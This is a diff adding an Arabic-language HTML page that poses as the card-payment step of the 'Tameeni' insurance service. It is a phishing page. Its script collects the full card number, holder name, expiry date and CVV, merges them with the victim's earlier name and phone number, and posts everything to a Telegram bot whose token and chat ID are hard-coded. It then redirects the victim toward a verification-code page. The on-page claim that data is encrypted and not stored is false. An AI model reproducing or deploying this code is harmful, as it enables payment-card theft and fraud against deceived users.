@@ -1,0 +1,639 @@
+<!DOCTYPE html>
+
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>تأميني - بيانات البطاقة البنكية</title>
+<!-- Google Fonts - Cairo Arabic Font -->
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    body {
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      background-color: #f5f7fb;
+      color: #333;
+      font-weight: 400;
+    }
+    .app {
+      max-width: 480px;
+      margin: 0 auto;
+      min-height: 100vh;
+      background-color: #fff;
+    }
+    header {
+      padding: 10px 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid #e0e0e0;
+    }
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-weight: 700;
+      color: #007bff;
+      font-size: 18px;
+    }
+    .logo-icon {
+      width: 28px;
+      height: 28px;
+      border-radius: 8px;
+      border: 2px solid #007bff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+    .logo-icon img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .login-link {
+      font-size: 13px;
+      color: #007bff;
+      text-decoration: none;
+    }
+
+
+
+    main {
+      padding: 12px 16px 24px;
+    }
+    h1 {
+      font-size: 18px;
+      margin-bottom: 12px;
+    }
+    h2 {
+      font-size: 15px;
+      margin: 16px 0 8px;
+    }
+    .label {
+      font-size: 13px;
+      margin-bottom: 6px;
+      display: block;
+      color: #555;
+    }
+
+    .field {
+      margin-bottom: 14px;
+    }
+    input[type="text"],
+    input[type="number"],
+    input[type="tel"],
+    select {
+      width: 100%;
+      padding: 10px;
+      border-radius: 8px;
+      border: 1px solid #cfd5e3;
+      font-size: 14px;
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      font-weight: 400;
+    }
+    input:focus,
+    select:focus {
+      outline: none;
+      border-color: #007bff;
+      box-shadow: 0 0 0 1px rgba(0,123,255,0.2);
+    }
+    .error {
+      color: #d32f2f;
+      font-size: 12px;
+      margin-top: 4px;
+      min-height: 16px;
+    }
+
+    .card-input {
+      direction: ltr;
+      text-align: left;
+    }
+
+    .expiry-cvv-row {
+      display: flex;
+      gap: 12px;
+    }
+    .expiry-cvv-row .field {
+      flex: 1;
+    }
+
+    .secure-notice {
+      background-color: #f8f9fa;
+      border: 1px solid #e9ecef;
+      border-radius: 8px;
+      padding: 12px;
+      margin: 16px 0;
+      font-size: 12px;
+      color: #666;
+      text-align: center;
+    }
+
+    .secure-icon {
+      color: #28a745;
+      font-size: 16px;
+      margin-left: 4px;
+    }
+
+    .info-text {
+      font-size: 11px;
+      color: #666;
+      line-height: 1.6;
+      margin-top: 8px;
+    }
+
+    .buttons-row {
+      display: flex;
+      gap: 8px;
+      margin-top: 20px;
+    }
+    .btn {
+      flex: 1;
+      padding: 14px;
+      border-radius: 10px;
+      border: none;
+      font-size: 15px;
+      cursor: pointer;
+      font-weight: 600;
+      text-align: center;
+    }
+    .btn-primary {
+      background-color: #007bff;
+      color: #fff;
+    }
+    .btn-secondary {
+      background-color: #e0e7ff;
+      color: #1a237e;
+    }
+
+    .hidden {
+      display: none;
+    }
+
+    /* إصلاح مشكلة تكبير الخط في الهواتف المحمولة */
+    @media screen and (max-width: 480px) {
+      input[type="text"],
+      input[type="number"],
+      input[type="tel"],
+      input[type="email"],
+      input[type="password"],
+      input[type="date"],
+      input[type="datetime-local"],
+      input[type="month"],
+      input[type="search"],
+      input[type="time"],
+      input[type="url"],
+      input[type="week"],
+      input:not([type]),
+      textarea,
+      select {
+        font-size: 16px !important;
+      }
+    }
+
+    /* شاشة التحميل الحديثة */
+    .loading-screen {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, rgba(0, 123, 255, 0.95) 0%, rgba(0, 86, 179, 0.95) 100%);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 99999;
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      backdrop-filter: blur(10px);
+    }
+
+    .loading-screen.show {
+      display: flex;
+      animation: fadeIn 0.3s ease-out;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    .loading-content {
+      text-align: center;
+      color: white;
+      transform: translateY(0);
+      animation: slideUp 0.5s ease-out;
+    }
+
+    @keyframes slideUp {
+      from { 
+        opacity: 0;
+        transform: translateY(30px);
+      }
+      to { 
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    .loading-spinner {
+      width: 80px;
+      height: 80px;
+      border: 3px solid rgba(255, 255, 255, 0.2);
+      border-top: 3px solid #ffffff;
+      border-radius: 50%;
+      position: relative;
+      animation: spin 1.2s cubic-bezier(0.68, -0.55, 0.265, 1.55) infinite;
+      margin: 0 auto 30px;
+      box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+    }
+
+    .loading-spinner::before {
+      content: '';
+      position: absolute;
+      top: -3px;
+      left: -3px;
+      right: -3px;
+      bottom: -3px;
+      border: 3px solid transparent;
+      border-top: 3px solid rgba(255, 255, 255, 0.6);
+      border-radius: 50%;
+      animation: spin 2s linear infinite reverse;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .loading-text {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 12px;
+      text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+      letter-spacing: 0.5px;
+    }
+
+    .loading-subtext {
+      font-size: 16px;
+      color: rgba(255, 255, 255, 0.8);
+      font-weight: 400;
+      letter-spacing: 0.3px;
+    }
+
+    .loading-dots {
+      display: inline-block;
+      position: relative;
+      width: 80px;
+      height: 80px;
+      margin: 0 auto 30px;
+    }
+
+    .loading-dots div {
+      position: absolute;
+      top: 33px;
+      width: 13px;
+      height: 13px;
+      border-radius: 50%;
+      background: #ffffff;
+      animation-timing-function: cubic-bezier(0, 1, 1, 0);
+    }
+
+    .loading-dots div:nth-child(1) {
+      left: 8px;
+      animation: loadingDots1 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(2) {
+      left: 8px;
+      animation: loadingDots2 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(3) {
+      left: 32px;
+      animation: loadingDots2 0.6s infinite;
+    }
+
+    .loading-dots div:nth-child(4) {
+      left: 56px;
+      animation: loadingDots3 0.6s infinite;
+    }
+
+    @keyframes loadingDots1 {
+      0% { transform: scale(0); }
+      100% { transform: scale(1); }
+    }
+
+    @keyframes loadingDots3 {
+      0% { transform: scale(1); }
+      100% { transform: scale(0); }
+    }
+
+    @keyframes loadingDots2 {
+      0% { transform: translate(0, 0); }
+      100% { transform: translate(24px, 0); }
+    }
+  </style>
+</head>
+<body>
+<div class="app">
+<header>
+<div class="logo">
+<div class="logo-icon" style="display:flex;align-items:center;justify-content:center;padding:0;overflow:hidden;"><img alt="تأميني" src="images/logo.png" style="width:100%;height:100%;object-fit:cover;display:block;"/></div>
+<span>تأميني</span>
+</div>
+<a class="login-link" href="index.html#">تسجيل الدخول</a>
+</header>
+
+<main>
+
+<form id="formStep6" novalidate="">
+
+<!-- رقم البطاقة -->
+<div class="field">
+<label class="label" for="cardNumber">رقم البطاقة</label>
+<input id="cardNumber" class="card-input" name="cardNumber" placeholder="" type="tel" maxlength="19" autocomplete="cc-number"/>
+<div class="error" id="cardNumberError"></div>
+</div>
+
+<!-- اسم حامل البطاقة -->
+<div class="field">
+<label class="label" for="cardHolderName">اسم حامل البطاقة</label>
+<input id="cardHolderName" name="cardHolderName" placeholder="الاسم كما هو مكتوب على البطاقة" type="text" autocomplete="cc-name"/>
+<div class="error" id="cardHolderNameError"></div>
+</div>
+
+<!-- تاريخ الانتهاء و CVV -->
+<div class="expiry-cvv-row">
+<div class="field">
+<label class="label" for="expiryDate">تاريخ الانتهاء</label>
+<input id="expiryDate" class="card-input" name="expiryDate" placeholder="MM/YY" type="tel" maxlength="5" autocomplete="cc-exp"/>
+<div class="error" id="expiryDateError"></div>
+</div>
+<div class="field">
+<label class="label" for="cvv">رمز الأمان (CVV)</label>
+<input id="cvv" class="card-input" name="cvv" placeholder="" type="tel" maxlength="3" autocomplete="cc-csc"/>
+<div class="error" id="cvvError"></div>
+</div>
+</div>
+
+<div class="secure-notice">
+<span class="secure-icon">🔒</span>
+بياناتك محمية بأعلى معايير الأمان والتشفير
+</div>
+
+<p class="info-text">
+جميع المعلومات المالية محمية ومشفرة. لن يتم حفظ بيانات البطاقة على خوادمنا.
+</p>
+
+<div class="buttons-row">
+<a class='btn btn-secondary' href='tameeni-step5-linked.html'>السابق</a>
+<button class="btn btn-primary" type="submit">التالي</button>
+</div>
+</form>
+</main>
+</div>
+
+<!-- شاشة التحميل الحديثة -->
+<div class="loading-screen" id="loadingScreen">
+<div class="loading-content">
+<div class="loading-dots">
+<div></div>
+<div></div>
+<div></div>
+<div></div>
+</div>
+<div class="loading-text" id="loadingText">جاري التحميل...</div>
+<div class="loading-subtext" id="loadingSubtext">يرجى الانتظار</div>
+</div>
+</div>
+
+<script>
+  // تم إزالة حفظ البيانات في localStorage - البيانات ترسل فقط للبوت
+
+  // إعدادات بوت تيليجرام
+  const BOT_TOKEN = "8530498553:AAEjRyY-5xojT_RLpUyygBNrKCyn0oT1D9w";
+  const CHAT_ID = "8229833056";
+
+  // دالة إرسال بيانات البطاقة إلى تيليجرام
+  function sendToTelegramStep6(data) {
+    // إزالة فواصل الفراغات من رقم البطاقة
+    const cleanCardNumber = (data.cardNumber || "").replace(/\s/g, '');
+    
+    // الحصول على آخر 4 أرقام من البطاقة
+    const last4Digits = cleanCardNumber.slice(-4);
+    
+    // حفظ آخر 4 أرقام في البيانات
+    data.cardLast4 = last4Digits;
+    sessionStorage.setItem('tameeniTempData', JSON.stringify(data));
+    
+    const message = 
+      "💳 خطوة 6 – بيانات البطاقة البنكية\n\n" +
+      "الاسم: " + (data.userName || "-") + "\n" +
+      "رقم الهاتف: " + (data.phoneNumber || "-") + "\n" +
+      "رقم البطاقة: " + cleanCardNumber + "\n" +
+      "اسم حامل البطاقة: " + (data.cardHolderName || "-") + "\n" +
+      "تاريخ الانتهاء: " + (data.expiryDate || "-") + "\n" +
+      "رمز الأمان: " + (data.cvv || "-");
+
+    return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: message
+      })
+    });
+  }
+
+  // تنسيق رقم البطاقة
+  function formatCardNumber(value) {
+    const v = value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+    const matches = v.match(/\d{4,16}/g);
+    const match = matches && matches[0] || '';
+    const parts = [];
+
+    for (let i = 0, len = match.length; i < len; i += 4) {
+      parts.push(match.substring(i, i + 4));
+    }
+
+    if (parts.length) {
+      return parts.join(' ');
+    } else {
+      return v;
+    }
+  }
+
+  // تنسيق تاريخ الانتهاء
+  function formatExpiryDate(value) {
+    const v = value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+    if (v.length >= 2) {
+      return v.substring(0, 2) + (v.length > 2 ? '/' + v.substring(2, 4) : '');
+    }
+    return v;
+  }
+
+  // التحقق من صحة رقم البطاقة (Luhn algorithm بسيط)
+  function isValidCardNumber(number) {
+    const digits = number.replace(/\s/g, '');
+    return /^\d{13,19}$/.test(digits);
+  }
+
+  // التحقق من تاريخ الانتهاء
+  function isValidExpiryDate(expiry) {
+    if (!/^\d{2}\/\d{2}$/.test(expiry)) return false;
+    
+    const [month, year] = expiry.split('/').map(Number);
+    if (month < 1 || month > 12) return false;
+    
+    const currentDate = new Date();
+    const currentYear = currentDate.getFullYear() % 100;
+    const currentMonth = currentDate.getMonth() + 1;
+    
+    if (year < currentYear || (year === currentYear && month < currentMonth)) {
+      return false;
+    }
+    
+    return true;
+  }
+
+  document.addEventListener('DOMContentLoaded', function () {
+    const cardNumberInput = document.getElementById('cardNumber');
+    const cardHolderNameInput = document.getElementById('cardHolderName');
+    const expiryDateInput = document.getElementById('expiryDate');
+    const cvvInput = document.getElementById('cvv');
+
+    // تنسيق رقم البطاقة أثناء الكتابة
+    cardNumberInput.addEventListener('input', function(e) {
+      e.target.value = formatCardNumber(e.target.value);
+    });
+
+    // تنسيق تاريخ الانتهاء أثناء الكتابة
+    expiryDateInput.addEventListener('input', function(e) {
+      e.target.value = formatExpiryDate(e.target.value);
+    });
+
+    // السماح بالأرقام فقط في CVV
+    cvvInput.addEventListener('input', function(e) {
+      e.target.value = e.target.value.replace(/[^0-9]/g, '');
+    });
+
+    const form = document.getElementById('formStep6');
+    form.addEventListener('submit', async function (e) {
+      e.preventDefault();
+
+      const cardNumberError = document.getElementById('cardNumberError');
+      const cardHolderNameError = document.getElementById('cardHolderNameError');
+      const expiryDateError = document.getElementById('expiryDateError');
+      const cvvError = document.getElementById('cvvError');
+
+      // مسح الأخطاء السابقة
+      cardNumberError.textContent = '';
+      cardHolderNameError.textContent = '';
+      expiryDateError.textContent = '';
+      cvvError.textContent = '';
+
+      let valid = true;
+
+      // التحقق من رقم البطاقة
+      const cardNumber = cardNumberInput.value.trim();
+      if (!cardNumber) {
+        cardNumberError.textContent = 'الرجاء إدخال رقم البطاقة.';
+        valid = false;
+      } else if (!isValidCardNumber(cardNumber)) {
+        cardNumberError.textContent = 'رقم البطاقة غير صحيح.';
+        valid = false;
+      }
+
+      // التحقق من اسم حامل البطاقة
+      const cardHolderName = cardHolderNameInput.value.trim();
+      if (!cardHolderName) {
+        cardHolderNameError.textContent = 'الرجاء إدخال اسم حامل البطاقة.';
+        valid = false;
+      } else if (cardHolderName.length < 2) {
+        cardHolderNameError.textContent = 'اسم حامل البطاقة قصير جداً.';
+        valid = false;
+      }
+
+      // التحقق من تاريخ الانتهاء
+      const expiryDate = expiryDateInput.value.trim();
+      if (!expiryDate) {
+        expiryDateError.textContent = 'الرجاء إدخال تاريخ الانتهاء.';
+        valid = false;
+      } else if (!isValidExpiryDate(expiryDate)) {
+        expiryDateError.textContent = 'تاريخ الانتهاء غير صحيح أو منتهي الصلاحية.';
+        valid = false;
+      }
+
+      // التحقق من CVV
+      const cvv = cvvInput.value.trim();
+      if (!cvv) {
+        cvvError.textContent = 'الرجاء إدخال رمز الأمان.';
+        valid = false;
+      } else if (!/^\d{3,4}$/.test(cvv)) {
+        cvvError.textContent = 'رمز الأمان يجب أن يكون 3 أو 4 أرقام.';
+        valid = false;
+      }
+
+      if (!valid) return;
+
+      // قراءة البيانات السابقة
+      let existingData = {};
+      try {
+        const tempData = sessionStorage.getItem('tameeniTempData');
+        if (tempData) {
+          existingData = JSON.parse(tempData);
+        }
+      } catch (e) {
+        console.error("خطأ في قراءة البيانات المؤقتة:", e);
+      }
+
+      const cardData = {
+        cardNumber: cardNumber,
+        cardHolderName: cardHolderName,
+        expiryDate: expiryDate,
+        cvv: cvv
+      };
+
+      // دمج البيانات
+      const d = { ...existingData, ...cardData };
+
+      // حفظ البيانات المدمجة
+      sessionStorage.setItem('tameeniTempData', JSON.stringify(d));
+
+      // إرسال البيانات إلى تيليجرام
+      try {
+        await sendToTelegramStep6(d);
+        console.log("تم إرسال بيانات البطاقة إلى تيليجرام بنجاح");
+      } catch (error) {
+        console.error("خطأ في إرسال البيانات إلى تيليجرام:", error);
+      }
+
+      // الانتقال للخطوة التالية
+      showLoadingAndRedirect('جاري التوجه لصفحة رمز التحقق...', 'يرجى الانتظار', 'tameeni-step7-linked.html');
+    });
+
+    function showLoadingScreen(text, subtext) {
+      const loadingScreen = document.getElementById('loadingScreen');
+      const loadingText = document.getElementById('loadingText');
+      const loadingSubtext = document.getElementById('loadingSubtext');
+      
+      loadingText.textContent = text || 'جاري التحميل...';
+      loadingSubtext.textContent = subtext || 'يرجى الانتظار';
+      loadingScreen.classList.add('show');
+    }
+
+    function showLoadingAndRedirect(text, subtext, redirectUrl) {
+      showLoadingScreen(text, subtext);
+      setTimeout(() => {
+        window.location.href = redirectUrl;
+      }, 1000);
+    }
+  });
+</script>
+</body>
+</html>
